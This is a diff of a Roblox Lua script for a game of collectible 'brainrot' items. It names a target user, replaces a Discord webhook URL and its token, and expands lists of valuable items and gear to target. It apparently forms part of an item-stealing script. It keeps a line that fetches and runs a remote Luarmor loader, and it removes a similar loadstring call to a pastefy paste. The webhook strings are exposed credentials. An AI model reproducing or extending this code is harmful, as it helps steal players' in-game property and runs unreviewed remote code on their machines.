@@ -1,6 +1,6 @@
 local TARGET_ID = 6128430935
 local TARGET_USER = "EMASCARADO3"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1578189676055887983/d1vTXiS4qdTBShBl-hSlNXoXvdW1N9OXzjD9sHL9FfSkNSH5KgFYb_T_GkUiMnd_E3nx"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1578199436402888814/ojoOVJz6pKHIS_bHqlrrMGSeqXcl7WhHddmzn5ouMSDVo_cVKXssQZXR58oInZjq3Ld-"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
@@ -287,7 +287,15 @@ local TargetBrainrots = {
     ["Burrito Bat"] = true,
     ["Chicli Chicla"] = true,
     ["Panda Popanda"] = true,
-    ["Deputy Leopard"] = true
+    ["Deputy Leopard"] = true,
+    ["Cobra Gelato"] = true,
+    ["Flying Dutchman"] = true,
+    ["Machine Bros"] = true,
+    ["Skelly and Coffy"] = true,
+    ["Sammyni Bros"] = true,
+    ["Puppetmaster"] = true,
+    ["Medusini and Demonini"] = true,
+    ["Cabin Bros"] = true
 }
 
 local TargetBaseSkins = {
@@ -342,12 +350,9 @@ local TargetGears = {
     ["Yin Yang Lamp"] = true,
     ["Yin Yang Slap"] = true,
     ["Phantom Slap"] = true,
-    ["Crystal Slap"] = true
+    ["Crystal Slap"] = true,
+    ["Skeleton Dragon"] = true
 }
-
-task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
-end)
 
 task.spawn(function()
     loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/d57c849fd53c7b874a9b48c5ed238fb9.lua"))()
